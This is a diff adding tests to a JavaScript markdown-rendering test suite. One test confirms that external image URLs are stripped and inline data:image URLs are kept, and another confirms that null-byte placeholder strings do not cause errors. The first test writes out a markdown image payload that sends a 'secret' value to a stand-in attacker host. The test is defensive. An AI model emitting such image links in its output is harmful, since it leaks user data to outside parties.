@@ -344,6 +344,17 @@ describe('Markdown Rendering', () => {
     it('sanitizeHtml removes handlers from raw HTML', () => {
       expect(sanitizeHtml('<b onclick="x()">t</b>')).to.equal('<b>t</b>')
     })
+
+    it('strips external image URLs to prevent data exfiltration while keeping data:image/', () => {
+      const external = renderMarkdown('![leak](https://evil.example/track?d=secret)')
+      expect(external).to.not.include('evil.example')
+      const inline = renderMarkdown('![ok](data:image/png;base64,iVBORw0KGgo=)')
+      expect(inline).to.include('data:image/png;base64,iVBORw0KGgo=')
+    })
+
+    it('ignores literal null-byte placeholder strings without throwing', () => {
+      expect(() => renderMarkdown('hello \x00D999\x00 and \x00I999\x00')).to.not.throw()
+    })
   })
 
   describe('KaTeX trust', () => {
